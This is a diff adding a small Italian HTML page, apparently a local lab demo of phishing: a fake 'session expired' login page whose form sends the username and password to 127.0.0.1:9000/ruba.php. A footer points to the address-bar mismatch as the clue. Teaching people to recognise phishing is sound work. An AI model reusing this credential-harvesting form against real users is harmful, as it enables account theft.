@@ -1,0 +1,17 @@
+<!doctype html>
+<html lang="it"><head><meta charset="utf-8"><title>Login</title>
+<style>body{font-family:system-ui,sans-serif;max-width:46rem;margin:2rem auto;padding:0 1rem}</style></head>
+<body>
+<!-- Copia fedele della pagina di login del sito vero: la vittima ci arriva da un link a localhost:8000 -->
+<p><a href="#">&larr; indice</a></p>
+<h1>Sessione scaduta</h1>
+<p>Per motivi di sicurezza inserisci di nuovo le tue credenziali.</p>
+<!-- >>> phishing -->
+<form method="get" action="http://127.0.0.1:9000/ruba.php">
+  <label>Username <input name="username"></label>
+  <label>Password <input name="password" type="password"></label>
+  <button>Entra</button>
+</form>
+<!-- <<< phishing -->
+<p style="color:#999;font-size:.85rem;margin-top:3rem">Guarda la barra degli indirizzi: siamo su 127.0.0.1:9000, non su localhost:8000.</p>
+</body></html>
